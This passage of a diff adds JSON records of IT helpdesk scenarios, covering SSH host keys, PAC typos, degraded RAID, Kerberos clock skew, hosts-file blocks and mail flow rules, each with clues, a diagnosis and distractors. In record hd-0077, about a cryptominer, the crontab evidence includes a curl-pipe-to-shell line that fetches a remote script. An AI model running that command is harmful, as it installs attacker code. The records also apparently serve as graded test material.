+    "error",
+    "remote",
+    "chg"
+   ],
+   "why": "Reinstalling the OS generated new SSH host keys. The Ansible control node still has the old one in known_hosts and correctly refuses to connect, so the run reports 'unreachable'. Verify the new key from the console, then replace the old entry (ssh-keygen -R db04).",
+   "lesson": "Ansible 'UNREACHABLE' does not always mean the network is down: read the message. 'Host key verification failed' after a reinstall means updating known_hosts, but only after you have checked the new key.",
+   "topics": [
+    "Linux",
+    "SSH",
+    "Ansible"
+   ],
+   "near": {
+    "firewall_rule": "The TCP connection succeeds and the SSH banner arrives. The client rejects what it sees."
+   },
+   "from": "Ivan, Linux Admin"
+  },
+  {
+   "id": "hd-0066",
+   "dx": "proxy",
+   "subj": "Intranet room booking gives a weird gateway timeout page",
+   "body": "Since Tuesday the room booking site shows a 'Gateway Timeout' page with some technical text at the bottom. The rest of the intranet seems OK. Other people on my floor say the same.",
+   "c": {
+    "error": "\"504 Gateway Timeout. The proxy server could not connect to rooms.corp.example.\" Footer: proxy01.corp.example",
+    "dns": "rooms.corp.example -> 10.12.5.40 (internal). Resolves fine.",
+    "chg": "CHG-4380 (Tue): PAC file updated to add new SaaS exclusions. Diff includes:\n- if (dnsDomainIs(host, \".corp.example\")) return \"DIRECT\";\n+ if (dnsDomainIs(host, \".corp.exmaple\")) return \"DIRECT\";",
+    "ping": "10.12.5.40 replies from the user's PC. The proxy sits in the DMZ and has no route to the 10.12.5.0/24 server network.",
+    "others": "\"Pretty sure it's everyone.\"",
+    "remote": "Other intranet pages work: they are on hosts listed by IP elsewhere in the PAC."
+   },
+   "key": [
+    "error",
+    "chg"
+   ],
+   "why": "A typo in Tuesday's PAC update broke the DIRECT exception for internal hosts, so browsers send rooms.corp.example to the proxy, which can't reach internal servers. The error page comes from the proxy, not the site. Fix the PAC file.",
+   "lesson": "If an error page names a proxy, the request went through the proxy. Internal sites need DIRECT in the PAC; after any PAC change, test one internal and one external URL.",
+   "topics": [
+    "Proxy/PAC",
+    "Web"
+   ],
+   "near": {
+    "dns_record": "The name resolves to the right internal IP. The browser never connects to it directly: who served the error page?"
+   },
+   "from": "Tomasz, Facilities"
+  },
+  {
+   "id": "hd-0067",
+   "dx": "raid_degraded",
+   "from": "Jonas, IT (junior)",
+   "subj": "backup02 nightly jobs twice as slow",
+   "body": "Backups to backup02 used to finish by 02:00. The last three nights they ran until 05:30. Free space is fine. Is it the new network switch we put in?",
+   "c": {
+    "res": "cat /proc/mdstat\nmd0 : active raid5 sdd1[3] sdc1[2] sdb1[1] sda1[0](F)\n      11720661504 blocks super 1.2 level 5, 512k chunk, algorithm 2 [4/3] [_UUU]",
+    "logs": "dmesg (3 days ago):\nata1.00: failed command: READ FPDMA QUEUED\nmd/raid:md0: Disk failure on sda1, disabling device.\nmd/raid:md0: Operation continuing on 3 devices.",
+    "svc": "mdadm --monitor is running and mailed a 'DegradedArray event' 3 days ago, to root@backup02, which isn't forwarded anywhere.",
+    "ping": "backup02 replies, 0% loss, <1 ms. Its switch port: 1000/full, no errors."
+   },
+   "key": [
+    "res",
+    "logs"
+   ],
+   "why": "One of the four disks in the software RAID 5 failed three days ago. Running degraded, every access to the missing disk's data has to be rebuilt from parity, so the backup jobs are much slower, and one more disk failure loses the backup store. Replace sda, let it resync, and forward root's mail somewhere monitored.",
+   "lesson": "A sudden slowdown on a storage server: check array health (/proc/mdstat, controller status) before the network. Alerts that go to a local root mailbox are alerts nobody reads.",
+   "topics": [
+    "Linux",
+    "Storage"
+   ],
+   "accept": [
+    "failed_disk"
+   ],
+   "near": {
+    "bad_cable": "The switch port is clean at 1 Gb/s. The slowdown is inside the box."
+   }
+  },
+  {
+   "id": "hd-0068",
+   "dx": "monitor_input",
+   "from": "Derek, Estimating",
+   "subj": "My computer went back to Windows 7??",
+   "body": "I came in and my screen shows a Windows 7 login for someone called ADMIN-OLD. My password doesn't work on it. Did IT downgrade me overnight?",
+   "c": {
+    "error": "\"'The user name or password is incorrect.' every time.\"",
+    "change": "\"The old estimating PC is still under my desk for the archive files. I think it's plugged into my screen as well.\"",
+    "ping": "EST-PC07 (Derek's Windows 11 PC) replies. OLD-EST01 also replies; it was never shut down.",
+    "remote": "RDP to EST-PC07 shows Derek's normal Windows 11 desktop, locked. At the desk: the monitor's input is set to VGA, which goes to the old tower. EST-PC07 is connected to the DisplayPort input.",
+    "ad": "dmorgan: enabled, not locked, no failed logons on the domain controllers this morning."
+   },
+   "key": [
+    "remote",
+    "change"
+   ],
+   "why": "The monitor has two computers attached. After the weekend it ended up on the input for the forgotten old PC, so Derek was typing his password into a different machine with its own local account. Switch the monitor back to DisplayPort and retire the old tower.",
+   "lesson": "When the screen shows something that can't be the user's PC, check which input the monitor is on before you touch the account.",
+   "topics": [
+    "Hardware",
+    "Displays"
+   ],
+   "near": {
+    "locked_out": "His domain account shows no failed logons at all. Which computer is he actually typing into?"
+   }
+  },
+  {
+   "id": "hd-0069",
+   "dx": "clock_skew",
+   "from": "Ahmed, Analytics",
+   "subj": "AD login to analytics01 fails, root works",
+   "body": "Since the server was patched and rebooted on Saturday none of us can ssh to analytics01 with our normal AD accounts. The local root account still works and our passwords work everywhere else.",
+   "c": {
+    "logs": "journalctl -u sssd: krb5_child[4410]: Clock skew too great\nkinit ahmed@CORP.EXAMPLE\nkinit: Clock skew too great while getting initial credentials",
+    "clock": "timedatectl on analytics01:\n  System clock synchronized: no\n  NTP service: inactive\nClock is 7 min 40 s behind DC01.",
+    "chg": "Saturday: OS patching and reboot. chronyd was started by hand months ago but never enabled, so it didn't start after the reboot; the VM came up with its hardware clock 7 minutes off.",
+    "ad": "All accounts fine, not locked. analytics01 computer account enabled.",
+    "ping": "analytics01 reaches DC01 and DC02 on 88/389 without problems."
+   },
+   "key": [
+    "logs",
+    "clock"
+   ],
+   "why": "Linux hosts joined to AD use Kerberos too, with the same 5-minute tolerance. chronyd wasn't enabled at boot, so after the reboot nothing corrected the clock and every AD login fails with 'Clock skew too great'. Run systemctl enable --now chronyd and point it at the DCs.",
+   "lesson": "Kerberos on Linux fails the same way as on Windows: 'Clock skew too great'. A time service that was only started by hand disappears at the next reboot; enable it.",
+   "topics": [
+    "Linux",
+    "Kerberos",
+    "NTP"
+   ],
+   "near": {
+    "pw_expired": "Their passwords work everywhere else, and kinit says nothing about credentials."
+   }
+  },
+  {
+   "id": "hd-0070",
+   "dx": "printer_firmware",
+   "from": "Kofi, Planning",
+   "subj": "A3 printer dead after I printed a site plan",
+   "body": "I sent a site plan PDF to the big A3 printer on the 2nd floor and now its display shows an error with a long number and nobody can print. I'm scared I broke it.",
+   "c": {
+    "error": "Control panel: '49.4C02 ERROR  Turn off then on'.",
+    "svc": "Print server queue PRN-2F-A3: Kofi's job 'site-plan-rev7.pdf' at the top with status Error, 9 jobs waiting behind it.",
+    "chg": "No changes. Printer firmware dated 2019. The vendor's newer firmware release notes list 'fixes 49.4C02 errors on certain PDF and PostScript jobs'.",
+    "remote": "After turning it off and on, the printer comes up Ready and the queue drains, until Kofi's job reaches it again: 49.4C02 once more. Other PDFs print fine.",
+    "ping": "Printer replies to ping while the error is displayed."
+   },
+   "key": [
+    "error",
+    "chg",
+    "remote"
+   ],
+   "why": "A 49.xxxx error on these printers is the firmware crashing. The old firmware can't process something in this one PDF and hangs the whole printer for everyone. Delete the job, restart the printer and update the firmware; as a workaround, print that file as an image.",
+   "lesson": "HP '49' errors are firmware crashes, usually triggered by one specific job. Clear the job, restart, then update firmware instead of replacing hardware.",
+   "topics": [
+    "Printing"
+   ],
+   "near": {
+    "spooler": "The print server is fine and still accepting jobs; the printer itself is showing the error."
+   }
+  },
+  {
+   "id": "hd-0071",
+   "dx": "group_missing",
+   "from": "Sam, Helpdesk colleague",
+   "subj": "Added her to 'Legal Team', still access denied",
+   "body": "Can you look at this one? Leonie needs the Contracts folder. I added her to 'Legal Team' an hour ago and she's logged off and on twice, still 'Access is denied'. I'm out of ideas.",
+   "c": {
+    "ad": "'Legal Team': type Distribution, scope Universal (mail-enabled, used for legal@). Leonie is now a member.\nContracts folder ACL: CORP\\SG-Legal-Contracts-RW : Modify. Leonie is NOT a member of SG-Legal-Contracts-RW.",
+    "remote": "whoami /groups in Leonie's session: Domain Users, SG-AllStaff, SG-Legal-Drive-R ... no SG-Legal-Contracts-RW, no 'Legal Team'.",
+    "error": "\"'You don't currently have permission to access this folder.' I click Continue and it says 'Access is denied'.\"",
+    "svc": "FILES02 healthy. Colleagues in SG-Legal-Contracts-RW open the folder normally."
+   },
+   "key": [
+    "ad",
+    "remote"
+   ],
+   "why": "Sam added her to a distribution (email) list with a similar name. Distribution groups have no security identity, never appear in the logon token and can't grant NTFS rights. Add her to SG-Legal-Contracts-RW and have her log off and on.",
+   "lesson": "Only security groups grant permissions. When 'adding her to the group' doesn't help, check the group type and compare whoami /groups with the folder's ACL.",
+   "topics": [
+    "Active Directory",
+    "NTFS permissions"
+   ],
+   "near": {
+    "share_perms": "Her colleagues get in through the same share. Compare her token with the folder's ACL."
+   }
+  },
+  {
+   "id": "hd-0072",
+   "dx": "hosts_file",
+   "from": "Peter, Sales",
+   "subj": "Teams and Outlook won't let me in from home",
+   "body": "Teams just spins on 'We're setting things up' and then says something went wrong. Outlook can't get through either. I'm at home on my own internet, and my wife's laptop gets on Teams fine.",
+   "c": {
+    "change": "\"I ran a free tool to stop Windows spying on me. It applied a big list of tweaks.\"",
+    "dns": "nslookup login.microsoftonline.com: resolves normally through the home router to Microsoft's addresses.",
+    "ping": "ping login.microsoftonline.com\nPinging login.microsoftonline.com [0.0.0.0] with 32 bytes of data:\nPING: transmit failed. General failure.",
+    "remote": "C:\\Windows\\System32\\drivers\\etc\\hosts has 140 new lines from the tool, including:\n0.0.0.0 login.microsoftonline.com\n0.0.0.0 login.live.com\n0.0.0.0 settings-win.data.microsoft.com",
+    "ipcfg": "Home router 192.168.1.1 gave a normal address, gateway and DNS server."
+   },
+   "key": [
+    "dns",
+    "ping",
+    "remote"
+   ],
+   "why": "The 'privacy' tool wrote hosts-file entries that send Microsoft's sign-in names to 0.0.0.0. nslookup queries DNS directly so it looks fine, but apps use the Windows resolver, which reads the hosts file first. Remove the entries (and the tool).",
+   "lesson": "A name that resolves fine in nslookup but goes somewhere else (or to 0.0.0.0) in apps: check the hosts file. Blocklist and 'debloat' tools often write to it.",
+   "topics": [
+    "Networking",
+    "Name resolution",
+    "Microsoft 365"
+   ],
+   "near": {
+    "proxy": "No proxy is involved; on this PC the sign-in name itself resolves to 0.0.0.0."
+   }
+  },
+  {
+   "id": "hd-0073",
+   "dx": "office_activation",
+   "from": "Lena, Project Office (contractor)",
+   "subj": "Word won't let me edit anything",
+   "body": "Every document opens but the editing buttons are greyed out and there's a yellow bar across the top. I got this laptop from IT last week. Teams and Outlook in the browser work fine.",
+   "c": {
+    "error": "\"Yellow bar: 'UNLICENSED PRODUCT  Most features of Word have been disabled because it hasn't been activated.'\"",
+    "remote": "Word > File > Account: 'Belongs to: paul.hendricks@corp.example'. Product Information: Microsoft 365 Apps for enterprise, unlicensed.",
+    "ad": "lena.kraus: Microsoft 365 E3 assigned, Office apps service plan enabled. paul.hendricks: leaver, account disabled and licences removed on 21 Nov.",
+    "change": "\"IT gave me Paul's old laptop. They said they'd cleaned it up.\""
+   },
+   "key": [
+    "remote",
+    "ad"
+   ],
+   "why": "The laptop was reissued without resetting Office, so Office is still activated with the leaver's identity, whose licence has been removed. Lena's own licence is fine. Sign Paul out under File > Account (and remove his work account from Windows), sign in as Lena, restart the apps.",
+   "lesson": "'Unlicensed' when the user definitely has a licence: check which account Office is activated with (File > Account). Reissued devices must be reset or have the previous user removed.",
+   "topics": [
+    "Microsoft 365",
+    "Licensing"
+   ],
+   "near": {
+    "license": "Lena's own licence is assigned and correct. Whose licence is Office actually checking?"
+   }
+  },
+  {
+   "id": "hd-0074",
+   "dx": "file_locked",
+   "from": "Maria, Purchasing",
+   "subj": "Supplier list opens read-only every time",
+   "body": "The supplier price list on the S: drive only opens read-only. I need to update prices today for the month-end run! I've closed and reopened Excel five times.",
+   "c": {
+    "error": "\"'Supplier prices 2026.xlsx is locked for editing by Tom Becker. Open a read-only copy, or click Notify to be notified when the document is no longer in use.'\"",
+    "others": "\"Tom's on holiday in Portugal until the 15th.\"",
+    "svc": "FILES01 > Computer Management > Shared Folders > Open Files: S:\\Purchasing\\Supplier prices 2026.xlsx, Accessed By tbecker, Open Mode Write+Read, open since 28 Nov 17:42 (his PC was left logged on).",
+    "ad": "mlopez: member of SG-Purchasing-RW. Effective access on the Purchasing folder: Modify."
+   },
+   "key": [
+    "svc",
+    "error"
+   ],
+   "why": "Tom left the workbook open on his PC before going on holiday, and Excel allows only one editor of a file on an SMB share. Maria's rights are fine. Get Tom's PC to close it (log him off remotely), or close the open file on the server; force-closing throws away any unsaved changes Tom had.",
+   "lesson": "'Locked for editing by <name>' is not a permissions problem. Find the open handle (Open Files on the file server) and get it closed; force-closing loses the other user's unsaved work.",
+   "topics": [
+    "Windows Server",
+    "File shares"
+   ],
+   "near": {
+    "group_missing": "She has Modify on the folder, and Excel named who is holding the file."
+   }
+  },
+  {
+   "id": "hd-0075",
+   "dx": "bad_cable",
+   "from": "Ines, Customer Service",
+   "subj": "Callers say I sound like a robot",
+   "body": "Customers keep saying my voice breaks up and they miss half of what I say. My headset is brand new. Colleagues on the same calls sound fine.",
+   "c": {
+    "svc": "show interfaces Gi1/0/22 (Ines's desk phone):\n  Full-duplex, 100Mb/s, media type is 10/100/1000BaseTX\n  2318 input errors, 2318 CRC, 0 frame, 0 overrun, 0 ignored\nNeighbouring ports Gi1/0/21 and Gi1/0/23: 0 CRC.",
+    "ping": "From her PC (connected through the phone) to the gateway: 4% loss, jitter up to 60 ms. From the PC next to her: 0% loss.",
+    "change": "\"Facilities fitted a new under-desk drawer unit on Monday.\"",
+    "remote": "Her headset on a colleague's phone: perfect audio. Under her desk the patch lead from the wall to the phone is trapped and kinked under the new drawer unit."
+   },
+   "key": [
+    "svc"
+   ],
+   "why": "The patch lead between wall and phone is crushed, corrupting frames (CRC errors on that port only). Voice traffic has no time for retransmission, so lost frames become choppy audio. Replace the lead and route it away from the drawers.",
+   "lesson": "Choppy calls from one desk: look at that switch port's error counters. Rising CRC errors on one port point to the cable or port, not to the codec, QoS or headset.",
+   "topics": [
+    "Networking",
+    "VoIP"
+   ],
+   "near": {
+    "stp_loop": "Only this one port has errors; a loop or broadcast storm would hit the whole floor."
+   }
+  },
+  {
+   "id": "hd-0076",
+   "dx": "clock_skew",
+   "from": "Monitoring + 14 users",
+   "subj": "FS02 shares asking everyone for a password",
+   "body": "Since about 9:15 everyone opening drives on FS02 gets a login box, and typing the right password doesn't help. FS01 is fine. Nobody changed anything on FS02 as far as I know.",
+   "c": {
+    "clock": "FS02: 09:41:07. DC01 (PDC emulator): 09:29:52. FS02 is 11 min 15 s ahead. w32tm /query /source on FS02: VM IC Time Synchronization Provider.",
+    "chg": "Last night: hardware vendor replaced the motherboard in HV03, the Hyper-V host that runs FS02. HV03's BIOS clock was set by hand at the depot.",
+    "logs": "Client PCs, System log: Security-Kerberos Event 3, 'A Kerberos error message was received ... Error Code: 0x25 KRB_AP_ERR_SKEW', server name FS02.",
+    "svc": "FS02: Server service running, all shares online, disk and CPU normal.",
+    "ad": "Users' accounts fine. FS02 computer account enabled."
+   },
+   "key": [
+    "clock",
+    "chg"
+   ],
+   "why": "FS02 is a VM that takes its time from its Hyper-V host through integration services. The host's clock was set wrong after the motherboard swap, so FS02 is 11 minutes ahead of the domain, and every Kerberos ticket presented to it fails the 5-minute check. Correct the host's time and make sure the VM syncs from the domain hierarchy.",
+   "lesson": "A VM can inherit a wrong clock from its host. When one server suddenly rejects everyone's logon, compare its time with the DC and check where it gets time from (w32tm /query /source).",
+   "topics": [
+    "Active Directory",
+    "Kerberos",
+    "Hyper-V"
+   ],
+   "near": {
+    "share_perms": "FS02 accepted the same people yesterday and nothing on its shares changed. Something about the server itself changed overnight."
+   }
+  },
+  {
+   "id": "hd-0077",
+   "dx": "cryptominer",
+   "from": "Monitoring alert",
+   "subj": "WEB07 load average above 30 for 6 hours",
+   "body": "ALERT: WEB07 (4 vCPU) load average > 30 for 6h. Response times on the internal wiki are 5-10x normal. No deploys this week.",
+   "c": {
+    "res": "top:\nload average: 32.10, 31.87, 30.95\n  PID USER      %CPU COMMAND\n 4121 www-data 389.0 [kswapd0]\n 2210 www-data   3.1 php-fpm: pool www\nfree -m: 5 GB free, swap unused.",
+    "svc": "ls -l /proc/4121/exe -> /tmp/.ICE-unix/.k/kswapd0 (deleted)\nss -tnp: ESTAB 10.10.3.17:51834 -> 198.51.100.77:3333 users:((\"kswapd0\",pid=4121))",
+    "logs": "crontab -l -u www-data:\n*/10 * * * * curl -fsSL http://198.51.100.77/k.sh | sh\n(added 2 days ago; nobody on the team recognises it)",
+    "chg": "Nothing logged. The wiki's file-upload plugin is 3 years out of date."
+   },
+   "key": [
+    "res",
+    "svc",
+    "logs"
+   ],
+   "why": "A cryptominer is running as the web server user, named like the kernel's kswapd0 thread, but real kernel threads run as root and have no executable in /tmp. It connects to a mining pool port and a cron entry re-downloads it. Isolate the server, find the way in (probably the outdated upload plugin) and rebuild rather than clean.",
+   "lesson": "A 'kernel thread' owned by a normal user, running from /tmp, with an outbound connection is malware in disguise. Check /proc/<pid>/exe and the user's crontab, and rebuild compromised servers.",
+   "topics": [
+    "Security",
+    "Linux"
+   ],
+   "near": {
+    "hdc_runaway_process": "A buggy process doesn't rename itself after a kernel thread, run from /tmp, and call out to port 3333."
+   }
+  },
+  {
+   "id": "hd-0078",
+   "dx": "outlook_profile",
+   "from": "Graham, Facilities",
+   "subj": "Outlook asks for my password every few minutes",
+   "body": "Since the weekend Outlook keeps popping up a Windows Security box asking for my password. I type it, it goes away, then it comes back. Mail on my phone works fine.",
+   "c": {
+    "chg": "Weekend: migration batch 7 moved Graham's mailbox from on-prem EXCH01 to Exchange Online.",
+    "remote": "Test E-mail AutoConfiguration: Autodiscover succeeds and returns Exchange Online settings. Control Panel > Mail: the existing profile (created 2019) still lists EXCH01.corp.example with Outlook Anywhere settings. A newly created profile connects to Exchange Online with no password box.",
+    "ad": "Account fine, not locked, password changed 12 days ago. Sign-in logs: successful sign-ins from Outlook mobile today.",
+    "others": "\"Most of batch 7 are fine. One or two others had the same thing.\""
+   },
+   "key": [
+    "remote",
+    "chg"
+   ],
+   "why": "The old Outlook profile still carries connection settings for the on-prem server, so after the move it keeps trying the old path and asking for credentials. Autodiscover itself works, and a fresh profile picks up the Exchange Online settings immediately. Create a new profile and remove the old one.",
+   "lesson": "If Autodiscover tests fine and a brand-new mail profile works, the old profile is the problem. Rebuild it instead of chasing passwords.",
+   "topics": [
+    "Outlook",
+    "Exchange Online"
+   ],
+   "near": {
+    "stale_creds": "Clearing saved passwords isn't the whole story: a brand-new mail profile on the same PC works with no password box at all."
+   }
+  },
+  {
+   "id": "hd-0079",
+   "dx": "display_cable",
+   "from": "Gloria, Reception",
+   "subj": "Everything on my screen looks pink",
+   "body": "Since this morning all the colours are off. White looks pink and our blue logo looks purple. Photos of people look like aliens. The PC itself seems to work normally.",
+   "c": {
+    "change": "\"The cleaners pulled the desk out last night to hoover behind it.\"",
+    "error": "\"No error. Funny thing: when I press the menu button on the screen, the screen's own menu looks normal, white text on grey. Only Windows is pink.\"",
+    "logs": "Display adapter: Intel UHD Graphics, driver unchanged since March. No display or driver errors in the System log.",
+    "remote": "A screenshot taken through the remote session looks perfect: white is white, the logo is blue. At the desk: the VGA plug behind the PC hangs at an angle with both thumbscrews undone. Touching it makes the picture flash green and back to pink."
+   },
+   "key": [
+    "error",
+    "remote"
+   ],
+   "why": "VGA carries red, green and blue on separate pins. With the plug half out, the green channel drops, and white minus green is magenta. The monitor's own menu and the remote screenshot are both correct, so the panel and the graphics output are fine; only the link between them is not. Reseat and screw in the plug, and replace the lead if a pin is bent.",
+   "lesson": "A colour cast on an analogue screen means a missing colour channel, almost always a loose or damaged lead. If the monitor's own menu looks right, the panel is fine.",
+   "topics": [
+    "Hardware",
+    "Displays"
+   ],
+   "near": {
+    "gpu_failing": "A remote screenshot has perfect colours, so the graphics card renders fine. Look at what happens after the picture leaves the PC."
+   }
+  },
+  {
+   "id": "hd-0080",
+   "dx": "vpn_client_cert",
+   "from": "Farid, Field Sales",
+   "subj": "VPN dead after months on the road",
+   "body": "I've been travelling since July. Now the VPN just fails. Hotel internet works, Outlook works. My password is right, I use it for Outlook every day.",
+   "c": {
+    "logs": "Application log, RasClient Event 20227: The user CORP\\farid.n dialed a connection named Corp AOVPN which has failed. The error code returned on failure is 13806.",
+    "error": "\"'IKE failed to find valid machine certificate. Contact your Network Security Administrator about installing a valid certificate in the appropriate Certificate Store.'\"",
+    "remote": "certlm.msc > Personal: certificate SALES-LT14.corp.example, template AOVPN-Device, expired 02 Nov 2026. No newer certificate. Autoenrollment renews it only when the laptop can reach the CA on the corporate network.",
+    "ad": "farid.n: enabled, not locked, password changed 3 weeks ago through the web portal.",
+    "clock": "Laptop clock correct (synced with time.windows.com while off-network)."
+   },
+   "key": [
+    "error",
+    "remote"
+   ],
+   "why": "The VPN authenticates the laptop with a machine certificate that auto-renews only on the corporate network. Farid has been away since July, so it expired and IKE has no valid certificate to present. Renew it (office visit, or a temporary renewal path) and renew well before expiry in future.",
+   "lesson": "Certificate-based VPNs fail with certificate errors, not password errors. Devices that never touch the LAN can't auto-renew: watch expiry dates for remote machines.",
+   "topics": [
+    "VPN",
+    "PKI"
+   ],
+   "near": {
+    "pw_expired": "His password works for Outlook, and Windows says it can't find a valid machine certificate, not that credentials are wrong.",
+    "cert_expired": "No server's certificate is involved; the one that expired lives on Farid's laptop."
+   }
+  },
+  {
+   "id": "hd-0081",
+   "dx": "ssh_key_unauth",
+   "from": "Rita, Data Engineering",
+   "subj": "Can't get into the ETL box from my new laptop",
+   "body": "On my old laptop `ssh rita@etl01` just worked. On the new one I get 'Permission denied (publickey)'. I set the new laptop up from scratch following the onboarding wiki.",
+   "c": {
+    "remote": "ssh -v rita@etl01\ndebug1: Authentications that can continue: publickey\ndebug1: Offering public key: /home/rita/.ssh/id_ed25519 ED25519 SHA256:Qm4xT1...kP0\ndebug1: Authentications that can continue: publickey\ndebug1: No more authentication methods to try.\nrita@etl01: Permission denied (publickey).",
+    "logs": "etl01 /var/log/auth.log:\nsshd[20914]: Connection closed by authenticating user rita 10.12.8.41 port 53302 [preauth]",
+    "svc": "etl01 ~rita/.ssh/authorized_keys: one line, 'ssh-rsa AAAAB3Nza... rita@old-laptop'. File mode 600, owned by rita; home directory 750.",
+    "ping": "etl01 resolves and answers on port 22; the host key fingerprint matches the one in her old known_hosts."
+   },
+   "key": [
+    "remote",
+    "svc"
+   ],
+   "why": "Only the old laptop's RSA public key is authorised on etl01. The new laptop offers a freshly generated ed25519 key that the server has never seen, so sshd refuses it. Add the new public key to authorized_keys (through an admin or a working session) and remove the old one when that laptop is retired.",
+   "lesson": "'Permission denied (publickey)' means the server accepted none of the keys you offered. Compare the 'Offering public key' lines in ssh -v with authorized_keys on the server.",
+   "topics": [
+    "Linux",
+    "SSH"
+   ],
+   "near": {
+    "ssh_hostkey": "The host key is unchanged and the connection reaches authentication. It's the server refusing her key, not the other way round.",
+    "firewall_rule": "Port 22 answers and sshd logs the attempt."
+   }
+  },
+  {
+   "id": "hd-0082",
+   "dx": "group_missing",
+   "from": "Aisha (new starter), Marketing",
+   "subj": "No printers on my laptop",
+   "body": "It's my first week. Everyone in Marketing has the 'Floor3-Colour' printer on their laptop and I've only got 'Microsoft Print to PDF'. I restarted twice.",
+   "c": {
+    "remote": "gpresult /r, user section:\n  Applied Group Policy Objects\n    Marketing-Drive-Maps\n    Default Domain Policy\n  The following GPOs were not applied because they were filtered out\n    Printers-Floor3\n        Filtering:  Denied (Security)",
+    "ad": "a.rahman: Domain Users, SG-Marketing-Drive. Colleague j.ward: Domain Users, SG-Marketing-Drive, SG-Floor3-Print. GPO Printers-Floor3 security filtering: SG-Floor3-Print.",
+    "svc": "Print server PRT01: Floor3-Colour queue online, 3 jobs printed in the last 10 minutes.",
+    "change": "\"IT set my account up last Friday from the new starter form.\""
+   },
+   "key": [
+    "remote",
+    "ad"
+   ],
+   "why": "The printer is deployed by a GPO that only applies to members of SG-Floor3-Print, and the new account was never added, so gpresult shows the GPO as denied by security filtering. Add her to the group; it applies after she logs off and on, because group membership is read at logon.",
+   "lesson": "gpresult 'Filtering: Denied (Security)' means the user or computer isn't in the group the GPO targets. Check memberships before blaming the print server or drivers.",
+   "topics": [
+    "Active Directory",
+    "Group Policy",
+    "Printing"
+   ],
+   "near": {
+    "printer_driver": "The queue was never installed at all: the policy that deploys it was filtered out."
+   }
+  },
+  {
+   "id": "hd-0083",
+   "dx": "cert_expired",
+   "from": "Dev team lead",
+   "subj": "Nobody can log in to the build server web UI",
+   "body": "Since 08:00 our build server's web login says 'Invalid username or password' for everyone, me included. The local admin account works. Logging in to Windows with the same accounts is fine.",
+   "c": {
+    "logs": "Build server log: javax.naming.CommunicationException: simple bind failed: dc02.corp.example:636 [Root exception is javax.net.ssl.SSLHandshakeException: PKIX path validation failed: java.security.cert.CertPathValidatorException: validity check failed]",
+    "svc": "openssl s_client -connect dc02.corp.example:636\n  subject=CN = DC02.corp.example\n  verify error:num=10:certificate has expired\nopenssl x509 -noout -enddate: notAfter=Dec  6 07:58:12 2026 GMT",
+    "clock": "Build server and DC02 both match NTP within a second.",
+    "chg": "June: the issuing CA was migrated to new hardware. Since then DC02's certificate autoenrollment has been failing silently.",
+    "ad": "Accounts fine, none locked."
+   },
+   "key": [
+    "logs",
+    "svc"
+   ],
+   "why": "The build server checks AD passwords over LDAPS (port 636). DC02's certificate expired at 07:58 because autoenrollment broke after the CA migration, so the TLS handshake fails and the app reports every login as invalid. Renew the DC certificate and fix autoenrollment.",
+   "lesson": "'Invalid password' for everyone at once is rarely about passwords. Read the app's own log; a TLS failure to the directory on port 636 points at the server's certificate.",
+   "topics": [
+    "PKI",
+    "Active Directory",
+    "LDAP"
+   ],
+   "near": {
+    "hdc_cert_chain": "The chain is fine; openssl names the problem exactly: the certificate has expired.",
+    "locked_out": "Nobody's account is locked, and the local admin works. The app can't talk to the directory at all."
+   }
+  },
+  {
+   "id": "hd-0084",
+   "dx": "subscription_lapsed",
+   "from": "Office Manager, Nordwerk (subsidiary)",
+   "subj": "Whole office: Outlook and Word stopped working at once",
+   "body": "All 12 of us at the Nordwerk office get 'reduced functionality' messages in Word and Excel since this morning and Outlook won't connect. The head office people are fine. Is Microsoft down?",
+   "c": {
+    "others": "All 12 users in the nordwerk.example tenant. Users in the parent company's tenant are fine.",
+    "svc": "Microsoft 365 service health for the Nordwerk tenant: all services healthy. Admin center > Billing > Your products: 'Microsoft 365 Business Standard, 12 licences, Disabled'. Expired 5 Nov 2026, disabled 5 Dec 2026.",
+    "chg": "Payment method on file: credit card ending 0042, expired 10/2026. Renewal and expiry notices went to it-admin@nordwerk.example, a mailbox nobody has read since their IT contractor left.",
+    "ad": "Users enabled, MFA fine, licences still shown as assigned from the Business Standard product."
+   },
+   "key": [
+    "svc",
+    "chg"
+   ],
+   "why": "The tenant's subscription couldn't renew because the card on file had expired. After the 30-day expired (grace) period it moved to Disabled, and users lose access to the apps and mail. Data is kept while disabled: update the payment method and reactivate the subscription in the admin center.",
+   "lesson": "A whole tenant losing Office at the same moment while service health is green: check subscription status under Billing, not individual users. Send billing notices to a monitored shared mailbox.",
+   "topics": [
+    "Microsoft 365",
+    "Licensing"
+   ],
+   "near": {
+    "license": "The licences are still assigned. The problem is one level up: the product they are assigned from."
+   }
+  },
+  {
+   "id": "hd-0085",
+   "dx": "mail_rule",
+   "from": "Sales Ops",
+   "subj": "Website enquiries stopped arriving",
+   "body": "We normally get 20-30 enquiries a day from the contact form on our website into sales@. Since Thursday we've had zero. Marketing says the form still shows 'Thank you, we'll be in touch'.",
+   "c": {
+    "chg": "Thursday: CHG-4410 moved the website from WEB01 (on-prem, 10.30.2.15) to a hosting provider. The form now sends from the host's outbound IP 203.0.113.45 as noreply@corp.example.",
+    "logs": {
+     "table": {
+      "columns": [
+       "Time",
+       "Sender",
+       "Recipient",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "Thu 11:02:10",
+        "noreply@corp.example",
+        "sales@corp.example",
+        "Receive",
+        "Message received from 203.0.113.45"
+       ],
+       [
+        "Thu 11:02:11",
+        "noreply@corp.example",
+        "sales@corp.example",
+        "Transport rule",
+        "Rule 'Anti-spoof: internal sender from external IP' matched. Action: delete the message without notifying anyone"
+       ],
+       [
+        "Thu 11:02:11",
+        "noreply@corp.example",
+        "sales@corp.example",
+        "Drop",
+        "Message deleted by a mail flow rule"
+       ]
+      ]
+     },
+     "note": "Exchange Online message trace for one form submission. Every submission since Thursday looks the same."
+    },
+    "dns": "corp.example SPF already includes ip4:203.0.113.45 (added in CHG-4410). The trace shows SPF=pass.",
+    "svc": "sales@ mailbox receives other mail normally. Quarantine: nothing from noreply@corp.example."
+   },
+   "key": [
+    "logs",
+    "chg"
+   ],
+   "why": "An old anti-spoofing mail flow rule deletes any message that claims a corp.example sender but arrives from an IP outside the company's ranges. The website's new host is outside those ranges, so every form message is silently deleted. Add the host as an exception (or send form mail from a dedicated subdomain).",
+   "lesson": "Mail that leaves fine and never arrives, with no bounce and nothing in quarantine: run a message trace. A silent 'delete' action in a mail flow rule explains a sudden total loss after an IP change.",
+   "topics": [
+    "Exchange Online",
+    "Mail flow"
+   ],
+   "near": {
+    "spf_fail": "SPF was updated and passes in the trace. Something acted on the message after it was accepted."
+   }
+  },
+  {
+   "id": "hd-0086",
+   "dx": "rogue_dhcp",
